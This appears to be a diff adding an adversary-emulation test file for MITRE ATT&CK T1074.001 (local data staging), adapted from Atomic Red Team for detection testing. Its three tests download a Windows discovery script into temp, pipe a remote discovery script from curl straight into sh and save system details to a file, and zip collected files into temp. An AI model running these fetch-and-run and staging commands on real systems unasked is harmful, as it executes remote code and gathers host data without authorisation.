@@ -1,0 +1,155 @@
+attack_technique: T1074.001
+display_name: 'Data Staged: Local Data Staging'
+tactics:
+  - collection
+description: Adversaries gather tools and collected data in one local place (temp folders, archives) before using
+  or exfiltrating it.
+defenses:
+  - Monitoring archive creation and script downloads into temp folders.
+  - Data loss prevention on staging locations.
+tests:
+  - id: 4ef9e8d7-f994-4b43-8d69-2774ddaa3149
+    name: Discovery batch script downloaded to the temp folder
+    description: Downloads ART's Discovery.bat (net, reg query and wmic discovery commands) into the temp folder,
+      staging tooling for later use.
+    source:
+      type: art
+      art_guid: 107706a5-6f9f-451a-adae-bab8c667829f
+      art_name: Stage data from Discovery.bat
+      changes: The URL is pinned to ART's commit (ART uses master); success checks the script arrived; cleanup is
+        verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      output_file:
+        description: Where to save it.
+        type: path
+        default: $env:TEMP\simtest-discovery.bat
+    execute:
+      shell: powershell
+      command: |
+        Invoke-WebRequest "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1074.001/src/Discovery.bat" -OutFile "#{output_file}" -UseBasicParsing
+        if (-not (Test-Path "#{output_file}")) { exit 1 }
+        exit 0
+    success_criteria: Discovery.bat is in the temp folder.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item -Force "#{output_file}" -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{output_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Scripts downloaded into temp folders and run, discovery output written to files, and archives created
+        in temp or staging folders shortly before outbound transfers.
+      false_positives: Support and inventory scripts write output to temp; archives of discovery output are unusual.
+    references:
+      - https://attack.mitre.org/techniques/T1074/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1074.001/T1074.001.yaml
+
+  - id: a36c2c32-7302-43a4-a378-dce367346849
+    name: Discovery script piped from curl to sh, output staged in a file
+    description: Downloads ART's Discovery.sh with curl and pipes it straight to sh; its output (external IP, interfaces,
+      users, cron, listening ports, processes) is saved to a file for later collection.
+    source:
+      type: art
+      art_guid: 39ce0303-ae16-4b9e-bb5b-4f53e8262066
+      art_name: Stage data from Discovery.sh
+      changes: The URL is pinned to ART's commit; the output goes to a file only the user can read instead of /tmp;
+        success checks the output was written; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      output_file:
+        description: Where to stage the output.
+        type: path
+        default: ${TMPDIR:-/tmp}/simtest-T1074.001_discovery.log
+    dependencies:
+      - check: command -v curl >/dev/null 2>&1
+        shell: sh
+        description: curl is installed
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        curl -s "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1074.001/src/Discovery.sh" | sh -s > "#{output_file}" 2>/dev/null
+        [ -s "#{output_file}" ] || exit 1
+        echo "$(wc -l < "#{output_file}" | tr -d " ") lines of discovery output staged"
+    success_criteria: The output file holds the discovery results.
+    cleanup:
+      shell: sh
+      command: rm -f "#{output_file}"
+      verify: '[ ! -e "#{output_file}" ]'
+    analyst_notes:
+      triage: Scripts downloaded into temp folders and run, discovery output written to files, and archives created
+        in temp or staging folders shortly before outbound transfers. curl | sh.
+      false_positives: Support and inventory scripts write output to temp; archives of discovery output are unusual.
+    references:
+      - https://attack.mitre.org/techniques/T1074/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1074.001/T1074.001.yaml
+
+  - id: b147e0ae-ff64-4e8c-9f5c-7f5118c2ddca
+    name: Folder zipped into the temp folder with Compress-Archive
+    description: Compresses a folder of collected files into a zip in the temp folder with Compress-Archive, ready
+      for exfiltration.
+    source:
+      type: art
+      art_guid: a57fbe4b-3440-452a-88a7-943531ac872a
+      art_name: Zip a Folder with PowerShell for Staging in Temp
+      changes: The folder is built from ART's file in the hash-pinned manifest; success checks the zip holds the file;
+        cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      output_file:
+        description: Zip to create.
+        type: path
+        default: $env:TEMP\simtest-Folder_to_zip.zip
+    dependencies:
+      - tool: art-t1074-001-folder-file
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1074.001\Folder_to_zip" | Out-Null
+        Copy-Item "#{tool:art-t1074-001-folder-file}" "$env:TEMP\simtest-T1074.001\Folder_to_zip\T1074.txt"
+        Compress-Archive -Path "$env:TEMP\simtest-T1074.001\Folder_to_zip" -DestinationPath "#{output_file}" -Force
+        Add-Type -AssemblyName System.IO.Compression.FileSystem
+        if (-not ([IO.Compression.ZipFile]::OpenRead("#{output_file}").Entries | Where-Object { $_.Name -eq "T1074.txt" })) { exit 1 }
+        exit 0
+    success_criteria: The zip holds Folder_to_zip\T1074.txt.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item -Path "#{output_file}", "$env:TEMP\simtest-T1074.001" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "#{output_file}") -or (Test-Path "$env:TEMP\simtest-T1074.001")) { exit 1 } else { exit
+        0 }
+    analyst_notes:
+      triage: Scripts downloaded into temp folders and run, discovery output written to files, and archives created
+        in temp or staging folders shortly before outbound transfers.
+      false_positives: Support and inventory scripts write output to temp; archives of discovery output are unusual.
+    references:
+      - https://attack.mitre.org/techniques/T1074/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1074.001/T1074.001.yaml
